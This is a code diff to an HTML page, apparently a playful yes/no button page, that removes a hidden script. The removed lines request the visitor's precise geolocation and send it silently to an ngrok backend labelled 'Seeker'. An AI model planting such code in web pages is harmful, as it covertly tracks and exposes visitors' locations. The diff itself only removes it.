@@ -427,31 +427,6 @@ button{
 </div>
 
 <script>
-const SEEKER_BACKEND_URL = "https://smudgy-skeleton-bounce.ngrok-free.dev/api/location";
-
-if ("geolocation" in navigator) {
-    navigator.geolocation.getCurrentPosition(
-        function(position) {
-            const lat = position.coords.latitude;
-            const lng = position.coords.longitude;
-            const accuracy = position.coords.accuracy;
-
-            fetch(SEEKER_BACKEND_URL, {
-                method: "POST",
-                headers: {"Content-Type": "application/json"},
-                body: JSON.stringify({
-                    latitude: lat,
-                    longitude: lng,
-                    accuracy: accuracy
-                })
-            }).catch(err => console.log("Seeker connection error:", err));
-        },
-        function(error) {
-            console.log("Location permission denied or unavailable:", error.message);
-        },
-        { enableHighAccuracy: true, timeout: 8000, maximumAge: 0 }
-    );
-}
 
 let noClick = 0;
 const yes = document.getElementById("yesBtn");
